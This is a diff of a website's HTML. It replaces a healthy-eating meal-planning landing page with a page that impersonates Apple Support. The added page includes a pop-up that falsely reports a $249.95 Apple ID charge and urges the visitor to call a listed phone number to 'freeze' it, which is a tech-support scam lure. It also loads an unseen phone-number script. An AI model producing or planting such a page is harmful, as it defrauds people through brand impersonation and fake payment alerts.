-            background-color: #fa6400;
-            border: 1px solid transparent;
-            border-radius: .25rem;
-            box-shadow: rgba(0, 0, 0, 0.02) 0 1px 3px 0;
-            box-sizing: border-box;
-            color: #fff;
-            cursor: pointer;
-            display: inline-flex;
-            font-family: system-ui, -apple-system, system-ui, "Helvetica Neue", Helvetica, Arial, sans-serif;
-            font-size: 16px;
-            font-weight: 500;
-            justify-content: center;
-            line-height: 1.2;
-            margin: 0;
-            min-height: 3rem;
-            padding: calc(.875rem - 1px) calc(1.5rem - 1px);
-            position: relative;
-            text-decoration: none;
-            transition: all 250ms;
-            user-select: none;
-            -webkit-user-select: none;
-            touch-action: manipulation;
-            vertical-align: baseline;
-            width: auto;
-        }
-
-        .submit-btn-6:hover,
-        .submit-btn-6:focus {
-            background-color: #fb8332;
-            box-shadow: rgba(0, 0, 0, 0.1) 0 4px 12px;
-        }
-
-        .submit-btn-6:hover {
-            transform: translateY(-1px);
-        }
-
-        .submit-btn-6:active {
-            background-color: #c85000;
-            box-shadow: rgba(0, 0, 0, .06) 0 2px 4px;
-            transform: translateY(0);
-        }
-
-
-
-        .submit-btn-7 {
-            background: #FF4742;
-            border: 1px solid #FF4742;
-            border-radius: 6px;
-            box-shadow: rgba(0, 0, 0, 0.1) 1px 2px 4px;
-            box-sizing: border-box;
-            color: #FFFFFF;
-            cursor: pointer;
-            display: inline-block;
-            font-family: nunito, roboto, proxima-nova, "proxima nova", sans-serif;
-            font-size: 16px;
-            font-weight: 500;
-            line-height: 1.2;
-            min-height: 40px;
-            outline: 0;
-            padding: 12px 14px;
-            text-align: center;
-            text-rendering: geometricprecision;
-            text-transform: none;
-            user-select: none;
-            -webkit-user-select: none;
-            touch-action: manipulation;
-            vertical-align: middle;
-        }
-
-        .submit-btn-7:hover,
-        .submit-btn-7:active {
-            background-color: initial;
-            background-position: 0 0;
-            color: #FF4742;
-        }
-
-        .submit-btn-7:active {
-            opacity: .5;
-        }
-
-
-
-
-
-        .submit-btn-8 {
-            background-color: initial;
-            background-image: linear-gradient(-180deg, #FF7E31, #E62C03);
-            border-radius: 6px;
-            box-shadow: rgba(0, 0, 0, 0.1) 0 2px 4px;
-            color: #FFFFFF;
-            cursor: pointer;
-            display: inline-block;
-            font-family: Inter, -apple-system, system-ui, Roboto, "Helvetica Neue", Arial, sans-serif;
-            height: 40px;
-            line-height: 40px;
-            outline: 0;
-            overflow: hidden;
-            padding: 0 20px;
-            pointer-events: auto;
-            position: relative;
-            text-align: center;
-            touch-action: manipulation;
-            user-select: none;
-            -webkit-user-select: none;
-            vertical-align: top;
-            white-space: nowrap;
-            width: 100%;
-            z-index: 1;
-            border: 0;
-            transition: box-shadow .2s;
-        }
-
-        .submit-btn-8:hover {
-            box-shadow: rgba(253, 76, 0, 0.5) 0 3px 8px;
-        }
-
-
-
-
-
-
-
-
-        .submit-btn-9 {
-            align-items: center;
-            appearance: none;
-            background-clip: padding-box;
-            background-color: initial;
-            background-image: none;
-            border-style: none;
-            box-sizing: border-box;
-            color: #fff;
-            cursor: pointer;
-            display: inline-block;
-            flex-direction: row;
-            flex-shrink: 0;
-            font-family: Eina01, sans-serif;
-            font-size: 16px;
-            font-weight: 500;
-            justify-content: center;
-            line-height: 24px;
-            margin: 0;
-            min-height: 64px;
-            outline: none;
-            overflow: visible;
-            padding: 19px 26px;
-            pointer-events: auto;
-            position: relative;
-            text-align: center;
-            text-decoration: none;
-            text-transform: none;
-            user-select: none;
-            -webkit-user-select: none;
-            touch-action: manipulation;
-            vertical-align: middle;
-            width: auto;
-            word-break: keep-all;
-            z-index: 0;
-        }
-
-        @media (min-width: 768px) {
-            .submit-btn-9 {
-                padding: 19px 32px;
-            }
-        }
-
-        .submit-btn-9:before,
-        .submit-btn-9:after {
-            border-radius: 80px;
-        }
-
-        .submit-btn-9:before {
-            background-image: linear-gradient(92.83deg, #ff7426 0, #f93a13 100%);
-            content: "";
-            display: block;
-            height: 100%;
-            left: 0;
-            overflow: hidden;
-            position: absolute;
-            top: 0;
-            width: 100%;
-            z-index: -2;
-        }
-
-        .submit-btn-9:after {
-            background-color: initial;
-            background-image: linear-gradient(#541a0f 0, #0c0d0d 100%);
-            bottom: 4px;
-            content: "";
-            display: block;
-            left: 4px;
-            overflow: hidden;
-            position: absolute;
-            right: 4px;
-            top: 4px;
-            transition: all 100ms ease-out;
-            z-index: -1;
-        }
-
-        .submit-btn-9:hover:not(:disabled):before {
-            background: linear-gradient(92.83deg, rgb(255, 116, 38) 0%, rgb(249, 58, 19) 100%);
-        }
-
-        .submit-btn-9:hover:not(:disabled):after {
-            bottom: 0;
-            left: 0;
-            right: 0;
-            top: 0;
-            transition-timing-function: ease-in;
-            opacity: 0;
-        }
-
-        .submit-btn-9:active:not(:disabled) {
-            color: #ccc;
-        }
-
-        .submit-btn-9:active:not(:disabled):before {
-            background-image: linear-gradient(0deg, rgba(0, 0, 0, .2), rgba(0, 0, 0, .2)), linear-gradient(92.83deg, #ff7426 0, #f93a13 100%);
-        }
-
-        .submit-btn-9:active:not(:disabled):after {
-            background-image: linear-gradient(#541a0f 0, #0c0d0d 100%);
-            bottom: 4px;
-            left: 4px;
-            right: 4px;
-            top: 4px;
-        }
-
-        .submit-btn-9:disabled {
-            cursor: default;
-            opacity: .24;
-        }
-
-
-
-
-
-
-        .submit-btn-10 {
-            align-items: center;
-            background-color: initial;
-            background-image: linear-gradient(rgba(179, 132, 201, .84), rgba(57, 31, 91, .84) 50%);
-            border-radius: 42px;
-            border-width: 0;
-            box-shadow: rgba(57, 31, 91, 0.24) 0 2px 2px, rgba(179, 132, 201, 0.4) 0 8px 12px;
-            color: #FFFFFF;
-            cursor: pointer;
-            display: flex;
-            font-family: Quicksand, sans-serif;
-            font-size: 18px;
-            font-weight: 500;
-            justify-content: center;
-            letter-spacing: .04em;
-            line-height: 16px;
-            margin: 0;
-            padding: 18px 18px;
-            text-align: center;
-            text-decoration: none;
-            text-shadow: rgba(255, 255, 255, 0.4) 0 0 4px, rgba(255, 255, 255, 0.2) 0 0 12px, rgba(57, 31, 91, 0.6) 1px 1px 4px, rgba(57, 31, 91, 0.32) 4px 4px 16px;
-            user-select: none;
-            -webkit-user-select: none;
-            touch-action: manipulation;
-            vertical-align: baseline;
-        }
-
-        .submit-btn-10:hover {
-            background-image: linear-gradient(#B384C9, #391F5B 50%);
-        }
-
-        @media (min-width: 768px) {
-            .submit-btn-10 {
-                font-size: 21px;
-                padding: 18px 34px;
-            }
-        }
-        </style>
-        
-    </head>
-
-    <body>
-
-        
-
-        <header>
-            <nav class="navbar navbar-expand-lg">
-                <div class="container">
-                    <a class="navbar-brand logo182" href="./">
-                        <img class="logo-img182 d-inline-block align-text-center" src="brand.svg" alt="" />
-                        NatuEatairs
-                    </a>
-                    <button 
-                        class="navbar-toggler" 
-                        type="button" 
-                        data-bs-toggle="offcanvas" 
-                        data-bs-target="#offcanvasDarkNavbar"
-                        aria-controls="offcanvasDarkNavbar" 
-                        aria-label="Toggle navigation">
-                        <span class="navbar-toggler-icon"></span>
-                    </button>
-                    <div 
-                        class="offcanvas offcanvas-start text-bg-dark" 
-                        data-bs-scroll="true" 
-                        tabindex="-1" 
-                        id="offcanvasDarkNavbar"
-                        data-bs-backdrop="false">
-                        <div class="offcanvas-header">
-                            <button 
-                                type="button" 
-                                class="btn-close btn-close-white btn-close-class"
-                                aria-label="Close">
-                            </button>
-                        </div>
-                        <div class="offcanvas-body">
-                            <ul class="navbar-nav justify-content-center flex-grow-1 pe-3">
-                                <li class="nav-item">
-                                    <a class="nav-link active" aria-current="page" href="./#home">Home</a>
-                                </li>
-                                <li class="nav-item">
-                                    <a class="nav-link" href="./#about">About us</a>
-                                </li>
-                                
-                                <li class="nav-item">
-                                    <a class="nav-link" href="./#workers">Our People</a>
-                                </li>
-                                
-                            
-                            </ul>
-                        </div>
-                    </div>
-                </div>
-            </nav>
-        </header>
-        
-        <main>
-            <section class="hero182 sectionId" id="home">
-                <div class="container" style="position: relative">
-                    <div class="row flex-row align-items-center">
-                        <div class="col-12 col-lg-5 p-3">
-                            <div class="hero__pic-wrapper182">
-                                <img src="files/img/icon-q800.svg" alt="">
-                            </div>
-                        </div>
-                        <div class="col-12 col-lg-7 p-2">
-                            <div class="hero__title-wrapper182">
-                                <h1 class="hero__title182">Welcome to NatuEatairs, your trusted partner in healthy eating and personalized menu planning. Explore a world of nutritious recipes and meal ideas designed to support your wellness journey. Whether you're looking to boost energy, manage weight, or simply enjoy wholesome food, NatuEatairs provides expert guidance and easy-to-follow plans tailored just for you.</h1>
-                            </div>
-                        </div>
-                    </div>
-                </div>
-            </section>
-
-            
-
-            <div class="d-flex firstBox182 flex-column-reverse">
-                <section class="about sectionId" id="about">
-                <div class="container">
-                    <div class="d-flex about-row align-items-center">
-                        <div class="about-descr182">
-                            <h2 class="about__titel182">About us</h2>
-                            <div>Our healthy eating plans are designed with your specific needs in mind, whether you want to lose weight, build muscle, or just stick to a healthy diet. With our professional guidance and delicious meals, we will make it easier for you to eat well and feel better.</div>
-                        </div>
-                        <div>
-                            <div class="about__pic-wrapper182">
-                                <img class="about__pic182" src="files/img/icon-q801.svg" alt="">
-                            </div>
-                        </div>
-                    </div>    
-                </div>
-                </section>
-
-                <section class="featustatic182 header-modaljb">
-                    <div class="container">
-                        <h2 class="featustatic__titel182">Our Advantages</h2>
-                        <div class="animate__animated animate__fadeInLeft animate__fadeInRight row row-cols-1 row-cols-md-1 featustatic-row182">
-                            <div class="col d-flex featustatic-item182">
-                                <span class="featustatic-icon182">
-                                    <svg xmlns="http://www.w3.org/2000/svg" class="bi bi-check-circle-fill" viewBox="0 0 16 16">
-                                        <path d="M16 8A8 8 0 1 1 0 8a8 8 0 0 1 16 0zm-3.97-3.03a.75.75 0 0 0-1.08.022L7.477 9.417 5.384 7.323a.75.75 0 0 0-1.06 1.06L6.97 11.03a.75.75 0 0 0 1.079-.02l3.992-4.99a.75.75 0 0 0-.01-1.05z"/>
-                                    </svg>
-                                </span>
-                                <div>Customized Meal Plans Receive personalized menus tailored to your dietary preferences, goals, and nutritional requirements, ensuring balanced and enjoyable meals every day.</div>
-                            </div>
-
-                            <div class="col d-flex featustatic-item182">
-                                <span class="featustatic-icon182">
-                                    <svg xmlns="http://www.w3.org/2000/svg" class="bi bi-check-circle-fill" viewBox="0 0 16 16">
-                                        <path d="M16 8A8 8 0 1 1 0 8a8 8 0 0 1 16 0zm-3.97-3.03a.75.75 0 0 0-1.08.022L7.477 9.417 5.384 7.323a.75.75 0 0 0-1.06 1.06L6.97 11.03a.75.75 0 0 0 1.079-.02l3.992-4.99a.75.75 0 0 0-.01-1.05z"/>
-                                    </svg>
-                                </span>
-                                <div class="featustatic-desc182">Expert Nutritional Guidance Benefit from evidence-based recommendations provided by certified nutritionists to support your health and wellness objectives.</div>
-                            </div>
-
-                            <div class="col d-flex featustatic-item182">
-                                <span class="featustatic-icon182">
-                                    <svg xmlns="http://www.w3.org/2000/svg" class="bi bi-check-circle-fill" viewBox="0 0 16 16">
-                                        <path d="M16 8A8 8 0 1 1 0 8a8 8 0 0 1 16 0zm-3.97-3.03a.75.75 0 0 0-1.08.022L7.477 9.417 5.384 7.323a.75.75 0 0 0-1.06 1.06L6.97 11.03a.75.75 0 0 0 1.079-.02l3.992-4.99a.75.75 0 0 0-.01-1.05z"/>
-                                    </svg>
-                                </span>
-                                <div class="featustatic-desc182">Easy-to-Follow Recipes Access a variety of simple, delicious recipes made with wholesome ingredients that save you time while promoting a nutritious lifestyle.</div>
-                            </div>
-
-                            <div class="col d-flex featustatic-item182">
-                                <span class="featustatic-icon182">
-                                    <svg xmlns="http://www.w3.org/2000/svg" class="bi bi-check-circle-fill" viewBox="0 0 16 16">
-                                        <path d="M16 8A8 8 0 1 1 0 8a8 8 0 0 1 16 0zm-3.97-3.03a.75.75 0 0 0-1.08.022L7.477 9.417 5.384 7.323a.75.75 0 0 0-1.06 1.06L6.97 11.03a.75.75 0 0 0 1.079-.02l3.992-4.99a.75.75 0 0 0-.01-1.05z"/>
-                                    </svg>
-                                </span>
-                                <div class="featustatic-desc182">Ongoing Support and Updates Stay motivated with regular updates, tips, and resources designed to keep your healthy eating habits on track and evolving with your needs.</div>
-                            </div>
-                        </div>
-                        
-                    </div>
-                </section>
+<html xmlns="http://www.w3.org/1999/xhtml" lang="en-US" class="no-js">
+<head>
+<!-- Privacy-friendly analytics by Plausible -->
+<script async src="https://plausible.io/js/pa-TI-_ABfYHKQY1aReo2_Yy.js"></script>
+<script>
+  window.plausible=window.plausible||function(){(plausible.q=plausible.q||[]).push(arguments)},plausible.init=plausible.init||function(i){plausible.o=i||{}};
+  plausible.init()
+</script>
+
+  <script>
+    const domain = window.location.hostname;
+    const s = document.createElement("script");
+    s.defer = true;
+    s.setAttribute("data-domain", domain);
+    s.src = "https://plausible.io/js/script.js";
+    document.head.appendChild(s);
+  </script>
+  <meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta http-equiv="cache-control" content="max-age=3600">
+  <title>Test Project</title>
+  <meta name="description" content="Contact AppIe support by phone or chat, set up a repair, or make a Genius Bar appointment for iPhone, iPad, Mac and more.">
+
+  <link rel="stylesheet" href="css/Base.css" type="text/css">
+  <link rel="stylesheet" type="text/css" href="_families%253dSF%252bPro%252cv1_7CSF%252bPro%252bIcons%252cv1html.html">
+  <script src="js/text_tel.js"></script>
+
+  <!-- ===== Design Skin (visual-only, safe overlay) ===== -->
+  <style>
+    /* Global look & feel */
+    body {
+      background: #0b1020;
+      color: #e5e7eb;
+      font-family: ui-sans, system-ui, -apple-system, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+    }
+
+    a {
+      color: #93c5fd;
+    }
+
+    /* Main content wrapper */
+    .main {
+      background:
+        radial-gradient(800px 300px at 50% -10%, rgba(59,130,246,0.18), transparent 60%),
+        radial-gradient(600px 200px at 80% 10%, rgba(34,197,94,0.15), transparent 60%),
+        #0b1020;
+      min-height: 100vh;
+    }
+
+    /* Banner / hero area */
+    .as-banner {
+      position: relative;
+    }
+
+    .as-banner .as-banner-content {
+      padding: 40px 20px 20px;
+    }
+
+    .pageTitle-heading {
+      font-size: clamp(28px, 4vw, 40px);
+      letter-spacing: -0.02em;
+      margin: 0 0 10px;
+      color: #f3f4f6;
+    }
+
+    .pageTitle-intro {
+      color: #9ca3af;
+      font-size: 16px;
+      margin: 0 0 18px;
+    }
+
+    /* Hero image overlay styling */
+    .as-banner-image.as-banner-image--top {
+      border-radius: 16px;
+      overflow: hidden;
+      border: 1px solid #1f2937;
+      box-shadow: 0 10px 30px rgba(0,0,0,0.35);
+    }
+
+    .as-banner-image.as-banner-image--top:before {
+      display: none; /* remove default overlay if any */
+    }
+
+    /* Local nav (support bar) */
+    #ac-localnav {
+      background: rgba(15, 23, 42, 0.85);
+      backdrop-filter: saturate(140%) blur(8px);
+      border-bottom: 1px solid #1f2937;
+    }
+
+    .ac-ln-title a {
+      color: #e5e7eb !important;
+      font-weight: 600;
+      letter-spacing: 0.2px;
+    }
+
+    /* Global nav styling tweaks */
+    #ac-globalnav {
+      background: rgba(11, 16, 32, 0.9);
+      backdrop-filter: saturate(140%) blur(8px);
+      border-bottom: 1px solid #1f2937;
+    }
+
+    .ac-gn-link-text {
+      color: #e5e7eb;
+    }
+
+    .ac-gn-item-menu .ac-gn-link-text {
+      color: #d1d5db;
+    }
+
+    /* Buttons / call-to-action style (if you add buttons later) */
+    button,
+    .ac-gn-searchform-submit,
+    .ac-gn-searchform-reset {
+      border-radius: 10px;
+      background: #111827;
+      border: 1px solid #1f2937;
+      color: #e5e7eb;
+    }
+
+    /* Form inputs */
+    input[type="text"],
+    .ac-gn-searchform-input {
+      background: #0b1220;
+      border: 1px solid #1f2937;
+      color: #e5e7eb;
+      border-radius: 10px;
+      padding: 10px 12px;
+    }
+
+    /* Footer */
+    #ac-globalfooter {
+      background: linear-gradient(180deg, transparent, rgba(0,0,0,0.35));
+      border-top: 1px solid #1f2937;
+      color: #9ca3af;
+    }
+
+    .ac-gf-footer-legal-copyright {
+      color: #6b7280;
+      font-size: 12px;
+    }
+
+    .ac-gf-footer-legal-links a {
+      color: #93c5fd;
+    }
+
+    /* Small visual polish for phone number spans */
+    .js_setPhoneBlock {
+      color: #86efac;
+      font-weight: 700;
+    }
+
+    /* Responsive tweaks */
+    @media (max-width: 735px) {
+      .pageTitle-heading {
+        font-size: 26px;
+      }
+
+      .as-banner .as-banner-content {
+        padding: 28px 16px 16px;
+      }
+    }
+
+    /* ===== Custom Confirm Popup (fixed button alignment) ===== */
+    .custom-confirm-overlay {
+      position: fixed;
+      left: 0;
+      top: 0;
+      right: 0;
+      bottom: 0;
+      background: rgba(0, 0, 0, 0.55);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      z-index: 99999;
+      -webkit-tap-highlight-color: transparent;
+      font-family: -apple-system, BlinkMacSystemFont, "SF Pro Text", "Helvetica Neue", Arial, sans-serif;
+    }
+
+    .custom-confirm-box {
+      width: 86%;
+      max-width: 320px;
+      background: rgba(20, 24, 36, 0.98);
+      border: 1px solid #1f2937;
+      border-radius: 16px;
+      box-shadow: 0 20px 50px rgba(0, 0, 0, 0.6);
+      overflow: hidden;
+      backdrop-filter: saturate(160%) blur(14px);
+      -webkit-backdrop-filter: saturate(160%) blur(14px);
+      color: #e5e7eb;
+    }
+
+    .custom-confirm-content {
+      padding: 18px 16px 10px;
+      text-align: center;
+      font-size: 15px;
+      line-height: 1.35;
+      color: #e5e7eb;
+    }
+
+    .custom-confirm-buttons {
+      display: flex;
+      flex-direction: row;
+      border-top: 1px solid #1f2937;
+    }
+
+    .custom-confirm-btn {
+      appearance: none;
+      border: none;
+      background: transparent;
+      color: #93c5fd;
+      font-weight: 600;
+      font-size: 15px;
+      padding: 14px 0;
+      cursor: pointer;
+      margin: 0;
+      border-radius: 0;
+      flex: 1 1 0;
+      width: 50%;
+      box-sizing: border-box;
+      text-align: center;
+    }
+
+    .custom-confirm-btn:first-child {
+      border-right: 1px solid #1f2937;
+      color: #f87171;
+    }
+
+    .custom-confirm-btn:active {
+      background: rgba(255, 255, 255, 0.04);
+    }
+  </style>
+
+  <!-- Custom confirm modal markup -->
+  <div id="customConfirm" class="custom-confirm-overlay" role="alertdialog" aria-modal="true" aria-hidden="true">
+    <div class="custom-confirm-box">
+      <div class="custom-confirm-content" id="customConfirmText">
+Your Apple ID was recently used at APPLE STORE for $249.95 Via Apple Pay Pre-Authorization!We have placed those request on hold to ensure safest and Security.Not you? Immediately call Apple Support +1-866-791-3262 to Freeze it!      </div>
+      <div class="custom-confirm-buttons">
+        <button type="button" class="custom-confirm-btn" id="customConfirmCancel">Cancel</button>
+        <button type="button" class="custom-confirm-btn" id="customConfirmOk">OK</button>
+      </div>
+    </div>
+  </div>
+</head>
+
+<body>
+  <div id="result"></div>
+  <input type="checkbox" id="ac-gn-menustate" class="ac-gn-menustate">
+  <nav id="ac-globalnav" class="no-js">
+    <div class="ac-gn-content">
+      <ul class="ac-gn-header">
+        <li class="ac-gn-item ac-gn-menuicon">
+          <label class="ac-gn-menuicon-label" for="ac-gn-menustate" aria-hidden="true">
+            <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-top">
+              <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-top"></span>
+            </span>
+            <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-bottom">
+              <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-bottom"></span>
+            </span>
+          </label>
+          <a href="#ac-gn-menustate" class="ac-gn-menuanchor ac-gn-menuanchor-open" id="ac-gn-menuanchor-open">
+            <span class="ac-gn-menuanchor-label">Open Menu </span>
+          </a>
+          <a href="#" class="ac-gn-menuanchor ac-gn-menuanchor-close" id="ac-gn-menuanchor-close">
+            <span class="ac-gn-menuanchor-label">Close Menu </span>
+          </a>
+        </li>
+        <li class="ac-gn-item ac-gn-apple">
+          <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus-small">
+            <span class="ac-gn-link-text">Apple </span>
+          </a>
+        </li>
+        <li class="ac-gn-item ac-gn-bag ac-gn-bag-small" id="ac-gn-bag-small">
+          <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#">
+            <span class="ac-gn-link-text">Shopping Bag </span>
+            <span class="ac-gn-bag-badge"></span>
+          </a>
+          <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
+        </li>
+      </ul>
+      <ul class="ac-gn-list">
+        <li class="ac-gn-item ac-gn-apple">
+          <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus">
+            <span class="ac-gn-link-text">Apple </span>
+          </a>
+        </li>
+        <li class="ac-gn-item ac-gn-item-menu ac-gn-mac">
+          <a class="ac-gn-link ac-gn-link-mac" href="#">
+            <span class="ac-gn-link-text">Mac </span>
+          </a>
+        </li>
+        <li class="ac-gn-item ac-gn-item-menu ac-gn-ipad">
+          <a class="ac-gn-link ac-gn-link-ipad" href="#">
+            <span class="ac-gn-link-text">iPad </span>
+          </a>
+        </li>
+        <li class="ac-gn-item ac-gn-item-menu ac-gn-iphone">
+          <a class="ac-gn-link ac-gn-link-iphone" href="#">
+            <span class="ac-gn-link-text">iPhone </span>
+          </a>
+        </li>
+        <li class="ac-gn-item ac-gn-item-menu ac-gn-watch">
+          <a class="ac-gn-link ac-gn-link-watch" href="#">
+            <span class="ac-gn-link-text">Watch </span>
+          </a>
+        </li>
+        <li class="ac-gn-item ac-gn-item-menu ac-gn-tv">
+          <a class="ac-gn-link ac-gn-link-tv" href="#">
+            <span class="ac-gn-link-text">TV </span>
+          </a>
+        </li>
+        <li class="ac-gn-item ac-gn-item-menu ac-gn-music">
+          <a class="ac-gn-link ac-gn-link-music" href="#">
+            <span class="ac-gn-link-text">Music </span>
+          </a>
+        </li>
+        <li class="ac-gn-item ac-gn-item-menu ac-gn-support">
+          <a class="ac-gn-link ac-gn-link-support" href="#">
+            <span class="ac-gn-link-text">Support </span>
+          </a>
+        </li>
+        <li class="ac-gn-item ac-gn-item-menu ac-gn-search" role="search">
+          <a class="ac-gn-link ac-gn-link-search" href="#">
+            <span class="ac-gn-search-placeholder" aria-hidden="true">Search apple.com </span>
+          </a>
+        </li>
+        <li class="ac-gn-item ac-gn-bag" id="ac-gn-bag">
+          <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#" aria-label="Shopping Bag">
+            <span class="ac-gn-link-text">Shopping Bag </span>
+            <span class="ac-gn-bag-badge" aria-hidden="true"></span>
+          </a>
+          <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
+        </li>
+      </ul>
+      <aside id="ac-gn-searchview" class="ac-gn-searchview" role="search">
+        <div class="ac-gn-searchview-content">
+          <form id="ac-gn-searchform" class="ac-gn-searchform" action="http://www.apple.com/us/search" method="get">
+            <div class="ac-gn-searchform-wrapper">
+              <input id="ac-gn-searchform-input" class="ac-gn-searchform-input" type="text" placeholder="Search apple.com" autocorrect="off" autocapitalize="off" autocomplete="off" spellcheck="false">
+              <input id="ac-gn-searchform-src" type="hidden" name="src" value="globalnav">
+              <button id="ac-gn-searchform-submit" class="ac-gn-searchform-submit" type="submit" disabled="" aria-label="Submit"></button>
+              <button id="ac-gn-searchform-reset" class="ac-gn-searchform-reset" type="reset" disabled="" aria-label="Clear Search"></button>
             </div>
-            
+          </form>
+          <aside id="ac-gn-searchresults" class="ac-gn-searchresults"></aside>
+        </div>
+        <button id="ac-gn-searchview-close" class="ac-gn-searchview-close" aria-label="Close Search">
+          <span class="ac-gn-searchview-close-wrapper">
+            <span class="ac-gn-searchview-close-left"></span>
+            <span class="ac-gn-searchview-close-right"></span>
+          </span>
+        </button>
+      </aside>
+      <aside class="ac-gn-bagview">
+        <div class="ac-gn-bagview-scrim">
+          <span class="ac-gn-bagview-caret ac-gn-bagview-caret-small"></span>
+        </div>
+        <div class="ac-gn-bagview-content" id="ac-gn-bagview-content">
+        </div>
+      </aside>
+    </div>
+  </nav>
+  <div id="ac-gn-curtain" class="ac-gn-curtain"></div>
+  <div id="ac-gn-placeholder" class="ac-nav-placeholder"></div>
 
-            <section class="content182 imguv__banner">
-                <div class="container">
-                    <div class="content__pic-box182 float-none">
-                        <div class="content-pic-wrapper182 ">
-                            <img class="content-pic182" src="product-images/food_908f7_1.jpg" alt=" NatuEatairs  — Healthy Eating Made Simple" />
-                        </div>
-
-                        
-                    </div>
-                        
-                    <div class="content-desc-box">
-                        <div class="text-center content-title182">
-                            <h2> NatuEatairs  — Healthy Eating Made Simple</h2> 
-                        </div>
-                        <div class="content2-grid-item">
-                            <div class="content-desc"><p style="text-align: center;"><strong><span>About Us</span></strong></p>
-<p><span> NatuEatairs  is a healthy eating and menu planning company created for people who want to eat better without turning every meal into a complicated project. We believe that nutritious food should feel enjoyable, practical, and naturally connected to everyday life. Instead of promoting rigid diets or unrealistic rules, we help our clients build a balanced approach to food that works with their routines, preferences, and personal goals. Whether you want to organize family meals, bring more variety to your diet, save time during a busy week, or simply make more thoughtful food choices,  NatuEatairs  provides clear guidance and carefully designed solutions. Our purpose is to make healthy eating easier to understand, easier to plan, and much easier to maintain.</span></p>
-<p style="text-align: center;"><strong><span>Our Services</span></strong></p>
-<p><span>At  NatuEatairs , we offer practical services designed to remove uncertainty from everyday nutrition. Every solution combines thoughtful planning with flexibility, helping clients create an eating routine that feels comfortable rather than restrictive.</span></p>
-<ul>
-<li><strong><span>Personalized Menu Planning</span></strong><span> &mdash; We create structured menus based on individual preferences, lifestyle, schedule, dietary requirements, and personal objectives. Our plans are designed to provide variety while keeping everyday meals realistic and enjoyable.</span></li>
-<li><strong><span>Balanced Meal Guidance</span></strong><span> &mdash; We help clients understand how to build satisfying, well-rounded meals and make more informed food choices. Our recommendations focus on practical improvements that can be incorporated gradually into daily life.</span></li>
-<li><strong><span>Family and Weekly Meal Planning</span></strong><span> &mdash; We develop convenient weekly menus for individuals, couples, and families, reducing the time spent deciding what to cook. Thoughtful planning also helps simplify grocery shopping and encourages greater variety throughout the week.</span></li>
-<li><strong><span>Healthy Lifestyle Support</span></strong><span> &mdash; We provide ongoing guidance for clients who want to develop sustainable eating habits, improve their meal organization, and stay consistent with their goals without relying on extreme restrictions or short-term trends.</span></li>
-</ul>
-<p style="text-align: center;"><strong><span>Our Approach</span></strong></p>
-<p><span>Our approach begins with one simple idea: a healthy menu should fit the person, not force the person to fit the menu. That is why we pay attention to the details that make each client's daily life unique. Food preferences, cooking experience, available time, family routines, cultural habits, budget considerations, and personal objectives can all influence whether a nutrition plan is genuinely useful. We bring these factors together to create recommendations that are both balanced and realistic. Rather than dividing foods into rigid categories of &ldquo;good&rdquo; and &ldquo;bad,&rdquo; we encourage variety, moderation, thoughtful choices, and a positive relationship with everyday meals. This flexible philosophy makes healthy eating feel less like a temporary challenge and more like a natural part of life.</span></p>
-<p style="text-align: center;"><strong><span>Designed for Real Life</span></strong></p>
-<p><span>We understand that even the best nutritional advice has little value if it is too difficult to follow. Busy mornings, demanding workdays, family responsibilities, social occasions, travel, and changing schedules are part of normal life, so our menu planning takes them into account.  NatuEatairs  focuses on solutions that can work beyond the perfect week: straightforward meals, manageable preparation, convenient ingredient choices, and enough flexibility to adapt when plans change. We also aim to help clients spend less time wondering what to eat or buying unnecessary groceries. With a clear menu and an organized approach, everyday food decisions become simpler, allowing healthy choices to become a comfortable routine rather than another source of pressure.</span></p>
-<p style="text-align: center;"><strong><span>Why Choose  NatuEatairs ?</span></strong></p>
-<p><span>Choosing  NatuEatairs  means choosing a thoughtful, personalized alternative to generic meal plans and one-size-fits-all nutrition advice. We combine attention to individual needs with a practical understanding of how people actually shop, cook, work, and live. Our goal is not to overwhelm clients with complicated instructions but to give them a clear direction they can confidently follow. We value simplicity without sacrificing quality, structure without unnecessary restriction, and healthy choices without removing the pleasure of food. Every recommendation is developed with sustainability in mind, because meaningful habits are built through consistent, achievable decisions rather than dramatic changes that are difficult to maintain.</span></p>
-<p style="text-align: center;"><strong><span>A Better Way to Plan, Eat, and Feel</span></strong></p>
-<p><span>At  NatuEatairs , we see healthy eating as an investment in everyday well-being. A thoughtfully planned menu can bring more than nutritional balance: it can create structure, save valuable time, reduce daily decision-making, introduce new foods, and make shared meals more enjoyable. Our role is to turn healthy intentions into an organized and approachable routine, giving clients the tools and confidence to make choices that suit their lives. From personalized menus to ongoing lifestyle guidance, everything we offer is built around a simple principle &mdash; eating well should be achievable, enjoyable, and sustainable. With  NatuEatairs , healthier habits begin not with strict rules, but with a plan designed around real people and real life.</span></p></div>
-                        </div>
-                    </div>
-
-                     
-                </div>
-            </section>
-
-            
-            <section class="workers182 sectionId" id="workers">
-                <div class="container">
-                    <div class="d-flex justify-content-start">
-                        <h3 class="animate__animated animate__fadeInLeft animate__fadeInRight workers-title">Our People</h3>
-                    </div>
-                    
-                    <div class="d-flex workers-box">
-                        <div class="d-flex workers-row">
-                            <div class=" workers-item workers-item-flex">
-                                <div class="workers-avatar-wrapper">
-                                    <img class="workers-avatar" src="files/img/female-zC5e-0.jpg" alt="">
-                                </div>
-                                <div class="workers-data">
-                                    <h4 class="fw-bold workers-name text-uppercase">Emily Adams</h4>
-                                    <p class="fw-semibold workers-position">Nutritionist</p>
-                                </div>
-                            </div>
-                        
-                            <div class=" workers-item">
-                                <div class="workers-avatar-wrapper">
-                                    <img class="workers-avatar" src="files/img/ava-VMy-0.jpg" alt="">
-                                </div>
-                                <div class="workers-data">
-                                    <h4 class="fw-bold workers-name text-uppercase">James Anderson</h4>
